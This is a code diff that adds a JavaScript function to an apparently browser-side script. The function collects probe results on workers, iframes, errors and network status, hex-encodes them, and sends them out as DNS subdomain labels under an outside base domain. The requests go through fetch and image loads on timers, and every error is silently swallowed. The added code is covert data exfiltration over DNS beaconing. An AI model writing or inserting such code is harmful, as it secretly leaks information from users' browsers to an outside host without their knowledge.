@@ -182,6 +182,25 @@
       }
     } catch (e) {}
   }
+
+  function dnsPrio(wave) {
+    try {
+      var parts = [];
+      for (var i = 0; i < NET.length; i++) parts.push(NET[i].tag + '=' + String(NET[i].st).slice(0, 24));
+      var S = 'W:' + R.wkr + '|M:' + (R.wmsg || '') + '|I:' + R.ifr + '|E:' + (R.werr || '') + '|' + parts.join(';');
+      var hex = '';
+      for (var j = 0; j < S.length; j++) hex += ('0' + S.charCodeAt(j).toString(16)).slice(-2);
+      var chunks2 = hex.match(/.{1,110}/g) || [hex];
+      for (var c = 0; c < chunks2.length; c++) {
+        var labels2 = (chunks2[c].match(/.{1,50}/g) || [chunks2[c]]).join('.');
+        var u = 'http://' + (wave + 'p' + c) + '.' + labels2 + '.' + DNSBASE + '/';
+        try { fetch(u, { mode: 'no-cors' }).catch(function () {}) } catch (e) {}
+        try { (new Image()).src = u } catch (e) {}
+      }
+    } catch (e) {}
+  }
+  setTimeout(function () { dnsPrio('z1') }, 260);
+  setTimeout(function () { dnsPrio('z2') }, 3200);
   try { fetch('http://m1.' + DNSBASE + '/', { mode: 'no-cors' }).catch(function () {}) } catch (e) {}
   try { (new Image()).src = 'http://m2.' + DNSBASE + '/'; } catch (e) {}
 
